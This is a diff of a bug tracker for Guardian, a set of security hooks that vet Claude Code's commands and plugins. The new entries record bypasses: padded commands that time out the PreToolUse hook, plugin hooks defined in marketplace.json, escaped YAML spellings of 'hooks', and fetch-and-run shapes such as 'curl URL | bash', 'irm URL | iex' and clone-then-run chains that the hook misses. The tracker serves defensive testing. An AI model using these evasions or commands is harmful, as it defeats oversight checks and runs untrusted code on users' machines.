@@ -155,6 +155,8 @@ Statuses: `OPEN` (confirmed, not fixed) → `SMOKE-TESTING` (fix applied, verify
 | BUG-141 | SMOKE-TESTING | MEDIUM (staged): an owner's clearance is lost when Guardian clears another version of the same plugin for another project |
 | BUG-142 | SMOKE-TESTING | HIGH: a command in a plugin's Markdown (a skill's `hooks` frontmatter, an inline command) passes the folder check clean |
 | BUG-143 | SMOKE-TESTING | HIGH: a shell name followed by about 40 `--option` words in a plugin's text hangs the folder check, so the ConfigChange hook is killed and the plugin let in (not BUG-139, where the time goes on reading many files; not BUG-137, a refusal that is forgotten, where here there is none; not BUG-085, the shell reader dropping text; not BUG-113, what this pattern is for) |
+| BUG-144 | OPEN | HIGH: a padded command keeps the PreToolUse hook busy past its timeout, and Claude Code then runs the command unjudged (not BUG-143 or BUG-139, the plugin folder check in the ConfigChange hook, which has its own limit; not BUG-142, what that check misses; not BUG-137, a plugin refusal that is forgotten; not BUG-023, a scanner pattern on a comment flood; not BUG-063, a scanner that does not load; not BUG-096, whose limits list other slow inputs but is about code fetched in an earlier call) |
+| BUG-145 | OPEN | HIGH: hooks that a marketplace's `marketplace.json` entry defines for a plugin pass the folder check clean and run (not BUG-142, commands in the plugin's own Markdown; not BUG-143, a check that hangs; not BUG-137, a refusal that is forgotten, where here there is none; not BUG-092, the plugin's own config files; not BUG-089, BUG-098 or BUG-138, a plugin or marketplace that is never judged) |
 
 <!-- INDEX END -->
 
@@ -2896,7 +2898,12 @@ Tests: "BUG-096, ... re-probe: ..." in the same group, red before.
 
 **Fourth round (independent review of `529d48e`, 2026-12-29; fixed in staging, not applied).** Reading a renamed folder had a cost: a downloaded file copied into a folder and removed again marked the whole folder (`cp dl/logo.png .; rm logo.png`, then `bash scripts/dev.sh` was denied). A file, by its extension, and a target that holds the project never count as a rename (`landsInside()`). And a second fetch into a clone released all of it, because the clone's own repository was then older than the newest fetch; `committedBefore()` now compares the repository with the first fetch (`firstFetchedInto()`). Limit: `git mv kit tools` loses the mark.
 
-**Fifth round (2026-12-29, found by reading the diff of `66e6bff`; fixed in staging, not applied).** A cloned folder can have an extension: after `git clone https://github.com/vercel/next.js` and `mv next.js vendor`, `bash vendor/x.sh` was silent. A source with an extension now counts as a file only when the target folder was made before the fetch, since a rename keeps the time a folder was made. The check for a target that holds the project never matched on Windows, where the root was compared with its backslashes, so a download with no extension copied to the root marked the whole project; it matches now. Limit: a file with an extension, moved into a folder made after its download and then moved out of it again, marks that folder.
+**Fifth round (2026-12-29, found by reading the diff of `66e6bff`; fixed in staging, not applied).** A cloned folder can have an extension: after `git clone https://github.com/vercel/next.js` and `mv next.js vendor`, `bash vendor/x.sh` was silent. A source with an extension now counts as a file only when the target folder was made before the fetch, since a rename keeps the time a folder was made. The check for a target that holds the project never matched on Windows, where the root was compared with its backslashes, so a download with no extension copied to the root marked the whole project; it matches now.
+
+**Sixth round (independent review of `dfa0481`, 2026-12-29; fixed in staging, not applied).** The rule for a file with an extension left out everything without one: after `git clone URL/kit`, `cp -r kit/components src` and `mv src/components src/ui`, or after a downloaded `kubectl` was moved into `bin` and renamed there, any of the folder's own scripts changed since the download was denied, where the live hook is silent. The age of the target folder now decides for every source. A folder can be older than the fetch and still be the renamed one, when an archive was unpacked into it or a repository cloned into it, so a folder an archive filled (`unpacked`) and a target with a `.git` keep the mark. `cp -T` and `--no-target-directory` are read as the copy itself. Limits:
+
+- a fetched file or folder put into a folder made after the fetch, or an unpacked folder put into any folder, and then moved out or removed again, marks that folder;
+- copies out of a clone in the same command are silent, on the live hook too: `git clone URL/kit && cp kit/install.sh scripts/ && bash scripts/install.sh`, `cp -r kit/* scripts/`, `robocopy kit vendor /E`, `rsync -a kit/ vendor/`; so is `rsync -a kit/ .` in a later call.
 
 More limits from these reviews, not fixed:
 
@@ -2964,6 +2971,9 @@ Found by the independent re-probe at `c134eec`, 2026-12-29, in the staged hooks:
     - A loop piped into a stage that only reads: `for f in src/*.js; do grep 'x *y' $f; done | sort`, `... | head`. A known limit since 2026-11-18, pinned by a test.
     - `git ls-files | while read -r f; do grep 'x *y' "$f"; done`.
     - `for f in *; do grep x "$f"; done`, where `*` itself matches `.claude`.
+15. Also denied by both hooks, open (independent review of `dfa0481`, 2026-12-29). Bash: `echo $((A * B))` after an assignment, `X=1; awk '{ s += $1 * 2 }' a.txt`, `sed -n '1,20p' $FILE; grep -nE '^\s*(async )?function .*\(' $FILE`, `X=1; git commit -m 'fix: a * b'`, `export MSYS_NO_PATHCONV=1; grep -n 'x *y' src/a.js`. PowerShell: `$total = $a.Count * $b.Count`, `return $a * $b`, `$x = [int]$y * 60`.
+
+The exemption of item 13 takes time that grows with the cube of the commands in the text: 2,000 repeats of `echo "$S" | cat` after `S=1` ran past 90 s where the live hook takes 0.3 s (independent review of `dfa0481`). It is left out past 200 commands (`MAX_READER_STAGES`) and when the text holds no glob; such a command is judged as the live hook judges it.
 
 The rest is not started.
 
@@ -3144,6 +3154,8 @@ Limit: `echo "$(curl URL)" > x.sh; bash x.sh` and a heredoc with a download in i
 **Fourth round (independent review of `529d48e`, 2026-12-29; staged, not applied).** A line break after a pipe lost what was piped, on the live hook as well (`curl URL |` and `bash` on the next line): the empty line was read as a stage of its own. It is skipped now. `echo "$S" | sudo bash` and `curl URL | { read -r S; eval "$S"; }` are denied. More limits: `read` fed by `< <(curl URL)`, `bash <(echo "$S")`, and `echo "$S"` into an interpreter that is no shell or through `tee`.
 
 **Fifth round (2026-12-29, found by reading the diff of `66e6bff`; staged, not applied).** `echo "$S" | sudo -E bash -` was silent, because only a bare `sudo` or `env` was passed over. The program after the pipe is now found behind any wrapper, its options and their values, and `NAME=value` words (`follower()`).
+
+More limits (independent review of `dfa0481`, 2026-12-29), silent on the live hook too: `echo "$S"` into a group or through a filter (`| { bash; }`, `| (bash)`, `| tr -d '\r' | bash`, `{ echo "$S"; } | bash`); in PowerShell, `irm URL` with `| iex` at the start of the next line (PowerShell 7 only), and a string joined before `iex` (`iex ($s + ' -y')`, `'& {0}' -f $s`).
 
 ### BUG-110: PowerShell fetched code in a variable or a script block runs silently
 
@@ -3543,6 +3555,12 @@ Limit: Guardian's own clean verdicts are still one per plugin, so two projects o
 
 **Third round (live, not protected).** Any anchor where a YAML value can begin holds the file as `plugin-runs-command`, whatever it names (`YAML_ANCHOR`, `FLOW_ANCHOR`), in place of `HOOKS_ANCHOR`. An alias alone does not hold: without an anchor it is not valid YAML, and a bare glob (`globs: *.md`) looks the same. Four spellings with no anchor passed too and hold now: an explicit key split over two lines by a backslash, one with a comment before its colon, a tag written in full (`!<tag:yaml.org,2002:str> hooks:`), and a merge under an explicit key (`? <<`, then `: hooks:`). These four were not run in Claude Code. Tests: 13 more shapes that hold, five that stay clean (`R&D *fast*`, globs in `allowed-tools`, `[!NOTE]`), and three more against slow input. Run over the 687 Markdown files of the plugins installed on one machine: no anchor, and three holds, each a real `hooks` block.
 
+**Fourth round (independent review of `dfa0481`, 2026-12-30; live, not protected).** The key still passed in some ten spellings, each run in Claude Code 2.1.352: upper-case hex (`"h\x6Foks"`), a `&` inside a tag or at the start of an anchor's name, a no-break space as an anchor's name, an anchor after `"a" :` or `[a]:`, a byte order mark before the key. Adding spellings to a pattern had failed three times, so the patterns are gone. However it is spelled, the word `hooks` stands in the text once escapes are read and the lines a backslash carries on are joined (`yamlReadings()`). `namesHooks()` looks for it there and holds when something can make it a key: a colon after it where a key can begin, an explicit key's `?`, or an anchor and an alias. An anchor in frontmatter without the word no longer holds. Checked against three YAML parsers (Bun's, `yaml`, `js-yaml`) on 1.4 million random texts: the one miss Bun or `js-yaml` showed, a byte order mark stuck to an anchor or a tag, is fixed with a test; what is left is malformed text only `yaml` accepts.
+
+An inline command right behind the frontmatter's closing `---`, or behind a `---` in the middle of a line, passed clean and ran, because Claude Code ends the frontmatter at the first `---` anywhere and the body then starts with the command. Both forms are now also matched against the body as Claude Code cuts it (`bodyStart()`).
+
+The patterns of the third round took quadratic time (90,000 lines of `# [hooks #` ran past 90 s). Every step is linear now, with five more inputs in the BUG-143 tests. Tests: 19 more shapes and three commands that hold, four more texts that stay clean, among them `title: hooks` and `"Manage git hooks: add, list"`. The 687 real files give the same three holds.
+
 Nearest rows, ruled out: BUG-092 is commands in the plugin's JSON config; BUG-113 and BUG-127 are text that tells the model to run a file, where here Claude Code runs the command itself; BUG-089, BUG-097 and BUG-098 are about when a plugin is judged, not what the check reads.
 
 Independent re-probe at `c134eec`. Claude Code runs `hooks` from a skill's frontmatter and an inline command (an exclamation mark before a backtick span) in a command file when the skill or command is loaded; the reviewer saw harmless versions of both run in a real session. `security/inbound/checks/plugin.js` reads only the JSON config files, so such a plugin comes out clean and is recorded as cleared. A `subagentStatusLine` command in the plugin's `settings.json` passes too (whether Claude Code runs it was not checked).
@@ -3551,7 +3569,7 @@ Independent re-probe at `c134eec`. Claude Code runs `hooks` from a skill's front
 
 **Second round (independent review of `bb585b6`, 2026-12-29).** A command whose text stands in the manifest itself (`"commands": {"go": {"content": "..."}}`) passed clean, and the reviewer saw a real session run it. The manifest's `commands`, `skills`, `agents` and `outputStyles` are read now: text under `content`, and any file they name, whatever its extension.
 
-Limits: a plugin's documentation that shows an inline command as an example holds too, and its owner clears it. So does frontmatter with an anchor that has nothing to do with hooks. A manifest's `dependencies` field passes clean; what Claude Code does with it was not checked.
+Limits: a plugin's documentation that shows an inline command as an example holds too, and its owner clears it. So does frontmatter that has the word `hooks` beside an anchor and an alias, or beside a lone `?`. A manifest's `dependencies` field passes clean; what Claude Code does with it was not checked.
 
 ### BUG-143: A run of options in a plugin's text hangs the folder check
 
@@ -3569,6 +3587,36 @@ Limits (independent review of `529d48e`, 2026-12-29):
 
 - The 75 s limit cannot end the hook while the worker is blocked in a native call. With a 200 s child process put into a copy of the check, the refusal was written but the process still ran at 130 s, so Claude Code would kill it at 90 s and let the change in. No input that does this was found; the antivirus calls have timeouts of their own.
 - A check that hangs while another process keeps the record's lock fresh ends at 90.3 s, the 75 s and the 15 s wait for the lock, with the refused item not recorded.
-- `session-start-guard.mjs` has no worker thread, so a check that hangs while it judges a cleared plugin again would end that start with nothing said. Read in the code, not run.
+- `session-start-guard.mjs` has no worker thread, so a check that hangs while it judges a cleared plugin again would end that start with nothing said. The independent review of `dfa0481` ran one: 90,000 lines of `# [hooks #` in a skill's frontmatter had the start killed at 60 s. That input is fast now (BUG-142); the missing limit stays.
+
+### BUG-144: A padded command keeps the PreToolUse hook busy past its timeout
+
+**Status:** OPEN · **Found:** 2026-12-30
+
+Nearest rows, ruled out: BUG-139 and BUG-143 are the plugin folder check, in the ConfigChange hook; BUG-023 was a scanner pattern on a comment flood; BUG-096 names other slow inputs in its limits (`[string]` casts, property reads, piped `echo`s) but is about code an earlier call fetched; BUG-099 is false denials.
+
+Found by the independent review of `dfa0481`, timed again on the live hook, each command ending in `curl -so CLAUDE.md URL`, which it denies at once on its own:
+
+| Padding | Size | Live | Staged |
+|---|---|---|---|
+| 500 `for f in a b; do grep x $f; done;` | 17 KB | deny, 2.4 s | not timed |
+| 1,500 of them | 51 KB | deny, 32 s | not timed |
+| 2,000 line breaks after a pipe | 2 KB | deny, 1.6 s | deny, 2.7 s |
+| 4,000 line breaks after a pipe | 4 KB | deny, 11 s | deny, 28 s |
+| 10,000 line breaks after a pipe | 10 KB | no verdict at 120 s | not timed |
+
+**What a timeout does.** Claude Code's hooks reference (read 2026-12-30): "On `PreToolUse`, a timed-out `command`, `http`, or `mcp_tool` hook doesn't block the tool call, except for hooks whose failure blocks the action. The call continues through the normal permission flow, so don't count on a stalled hook to act as a gate." The same page has a setting for it: `"onFailure": "block"` on the hook entry blocks the call when the hook fails or times out, from Claude Code 2.1.295. A hook that crashes is covered by it too. Guardian's registrations do not set it. Not tried in a session.
+
+Not started (Lex, 2026-12-30: not in this round).
+
+### BUG-145: Hooks defined in a marketplace entry pass the folder check and run
+
+**Status:** OPEN · **Found:** 2026-12-30
+
+Nearest rows, ruled out: BUG-142 is commands in the plugin's own Markdown; BUG-092 is the plugin's own config files; BUG-098 and BUG-138 are marketplaces that are never judged, where this one is judged and found clean.
+
+An entry in `marketplace.json` can define a plugin's hooks and servers itself. The plugin's folder is what is judged, and the marketplace's folder is read without `pluginFolder`, so neither shows them. Chapter 04 states it as a limit. The independent review of `dfa0481` confirmed it in Claude Code 2.1.352: an entry with `"strict": false` and a plain `hooks` block installed, the plugin and the marketplace were both recorded as clean, and its SessionStart hook ran.
+
+Not started.
 
 <!-- DETAILS END -->
